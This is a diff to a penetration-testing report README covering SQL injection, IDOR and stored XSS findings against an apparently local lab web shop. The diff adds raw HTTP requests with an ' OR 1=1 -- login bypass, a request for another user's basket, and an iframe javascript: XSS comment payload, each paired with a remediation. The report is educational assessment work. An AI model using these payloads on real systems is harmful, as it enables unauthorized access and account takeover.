@@ -20,7 +20,24 @@ This project demonstrates a manual Vulnerability Assessment and Penetration Test
     2. Injected the payload `' OR 1=1 --` into the email field.
     3. The backend database evaluated `1=1` as true, ignoring the password check and granting access to the first user in the database (admin).
 * **Remediation:** * Implement **Parameterized Queries (Prepared Statements)** to ensure the database treats input strictly as data, not executable code.
-    * Utilize Object-Relational Mapping (ORM) frameworks to abstract SQL commands securely.
+   * Utilize Object-Relational Mapping (ORM) frameworks to abstract SQL commands securely.
+ 
+     
+POST /rest/user/login HTTP/1.1
+Host: localhost:3000
+Content-Type: application/json
+Content-Length: 51
+Connection: close
+
+{
+  "email": "' OR 1=1 --",
+  "password": "randomPassword123!"
+}
+
+Note: The backend evaluates the ' OR 1=1 -- statement as true, ignoring the password validation and logging the attacker into the first administrative account.
+
+
+
 
 ### 2. Broken Object Level Authorization (IDOR)
 * **Severity:** High (CVSS: 7.5)
@@ -34,6 +51,35 @@ This project demonstrates a manual Vulnerability Assessment and Penetration Test
 * **Remediation:**
     * Implement server-side authorization checks for every API request to verify that the logged-in user's session token matches the owner of the requested object.
     * Replace predictable, sequential IDs with unpredictable identifiers (e.g., UUIDs).
+ 
+GET /rest/basket/1 HTTP/1.1
+Host: localhost:3000
+Authorization: Bearer eyJhbGciOiJIUzI1NiIsIn...
+Accept: application/json
+Connection: close
+
+
+HTTP/1.1 200 OK
+Content-Type: application/json; charset=utf-8
+Content-Length: 215
+
+{
+  "status": "success",
+  "data": {
+    "id": 1,
+    "UserId": 1,
+    "Products": [
+      {
+        "id": 1,
+        "name": "Apple Juice (1000ml)",
+        "price": 1.99
+      }
+    ]
+  }
+}
+
+
+      
 
 ### 3. Stored Cross-Site Scripting (XSS)
 * **Severity:** High (CVSS: 8.9)
@@ -46,6 +92,10 @@ This project demonstrates a manual Vulnerability Assessment and Penetration Test
 * **Remediation:**
     * Apply strict **Context-Aware Output Encoding** before rendering user-supplied data in the browser.
     * Implement a robust Content Security Policy (CSP) header to restrict the sources from which scripts can be loaded and executed.
+{"comment": "Great store! <iframe src=\"javascript:alert('XSS-Exploit')\">", "rating": 5}
+
+
+
 
 ---
 *Note: This assessment was conducted in a strictly isolated, authorized, and legal laboratory environment.*
